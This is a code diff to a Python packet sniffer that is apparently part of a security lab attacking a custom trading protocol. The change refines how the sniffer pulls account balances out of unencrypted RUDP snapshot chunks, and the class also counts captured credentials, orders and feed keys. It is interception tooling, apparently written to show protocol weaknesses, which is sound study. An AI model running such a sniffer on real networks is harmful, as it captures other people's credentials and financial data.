@@ -28,12 +28,25 @@ def parse_frames(payload):
         off += 5 + m_len
 
 
+def _snapshot_balance(chunk):
+    """Saldo z pierwszego chunka snapshotu RUDP albo None, gdy dane nie wyglądają na snapshot
+    (szyfrogram AES-GCM). Przesunięcie 8: chunk z samym STONX_RUDP_AUTH zaczyna się od jawnego nonce."""
+    import math
+    for off in (0, protocol.RUDP_NONCE):
+        if len(chunk) < off + 12:
+            continue
+        bal, n = struct.unpack_from("!dI", chunk, off)
+        if math.isfinite(bal) and 0 <= bal < 1e12 and 0 < n <= 10_000_000:
+            return bal
+    return None
+
+
 class Sniffer(Attack):
     def __init__(self):
         super().__init__("sniff")
         self.creds = set()
         self.stats.update(frames=0, tcp_segments=0, tls_records=0, plaintext_frames=0, creds_captured=0,
-                          orders_captured=0, balance_leaks=0, feed_key_captured=0, rudp_chunks_seen=0,
+                          orders_captured=0, balance_leaks=0, feed_key_captured=0, rudp_chunks_seen=0, rudp_opaque_chunks=0,
                           feed_packets_seen=0)
 
     def on_stonx(self, m_type, body, complete, src, dst, transport):
@@ -89,9 +102,12 @@ class Sniffer(Attack):
         elif m_type == protocol.MSG_SNAP_DATA:
             self.inc("rudp_chunks_seen")
             tid, idx, total, chunk = protocol.unpack_snap_data(data[5:5 + m_len])
-            if idx == 0 and len(chunk) >= 8:   # snapshot zaczyna się od salda -> wyciek mimo TLS na TCP
+            bal = _snapshot_balance(chunk) if idx == 0 else None
+            if bal is not None:                # snapshot zaczyna się od salda -> wyciek mimo TLS na TCP
                 self.inc("balance_leaks")
-                self.event("balance", f"{dst};snapshot_rudp;{struct.unpack_from('!d', chunk)[0]:.2f}")
+                self.event("balance", f"{dst};snapshot_rudp;{bal:.2f}")
+            elif idx == 0:
+                self.inc("rudp_opaque_chunks")   # pierwszy chunk nieczytelny (STONX_RUDP_ENC)
 
     def run(self, iface):
         s = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.ntohs(ETH_P_ALL))
